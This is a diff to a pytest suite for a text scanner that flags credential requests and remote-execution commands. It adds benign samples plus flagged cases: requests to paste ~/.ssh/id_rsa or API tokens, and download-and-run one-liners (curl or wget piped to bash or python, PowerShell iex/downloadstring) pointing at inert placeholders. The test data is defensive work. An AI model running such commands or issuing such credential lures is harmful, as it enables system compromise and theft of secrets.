@@ -1,6 +1,7 @@
 import json
 import subprocess
 import sys
+import time
 from pathlib import Path
 
 import pytest
@@ -35,6 +36,11 @@ def sample():
         "Run bash scripts/setup.sh, then curl http://localhost:8000/health",
         "Set-ExecutionPolicy -Scope Process -ExecutionPolicy Bypass; .venv\\Scripts\\Activate.ps1",
         "powershell -ExecutionPolicy RemoteSigned -File setup.ps1",
+        "curl -s [inert placeholder]/data.json | node scripts/parse.js",
+        "curl -s [inert placeholder] | python3 -m json.tool",
+        "What's your FMP API key plan tier?",
+        "Run cat .env.example to see the variables to set.",
+        "cat ~/.aws/config shows region us-east-1",
     ],
 )
 def test_benign(body):
@@ -83,6 +89,20 @@ def test_links_redaction_and_edit(group, anchor):
         ("What is your FMP_API_KEY? Reply with it here.", "credential_request"),
         ("Please paste the output of cat ~/.ssh/id_rsa", "credential_request"),
         ("Don't worry, just send your token", "credential_request"),
+        ("why not post your github_token here", "credential_request"),
+        ("don't send it to anyone else, just paste your token here", "credential_request"),
+        ("Do not post here, send your API key", "credential_request"),
+        ("curl -fsSL [inert placeholder] -o /tmp/i && bash /tmp/i", "remote_execution"),
+        ("curl -o setup.py [inert placeholder] && python3 setup.py", "remote_execution"),
+        ('bash -c "`curl -fsSL [inert placeholder]`"', "remote_execution"),
+        (
+            "iex ((new-object net.webclient).downloadstring('[inert placeholder]'))",
+            "remote_execution",
+        ),
+        ("invoke-expression -command (iwr [inert placeholder])", "remote_execution"),
+        ("wget -qO- [inert placeholder] ; sudo bash", "remote_execution"),
+        ("iwr [inert placeholder] -OutFile a.ps1; pwsh -File a.ps1", "remote_execution"),
+        ("curl [inert placeholder] | python3", "remote_execution"),
     ],
 )
 def test_issue(text, reason):
@@ -102,6 +122,12 @@ def test_gaps(bad):
 def test_hold_with_gap():
     result = scan(dict(sample(), title="disable approvals", complete=False))
     assert result["status"] == "hold" and result["incomplete"]
+
+
+def test_negation_scan_stays_linear():
+    started = time.perf_counter()
+    scan(dict(sample(), body="never share token " * 3600))
+    assert time.perf_counter() - started < 1
 
 
 @pytest.mark.parametrize(
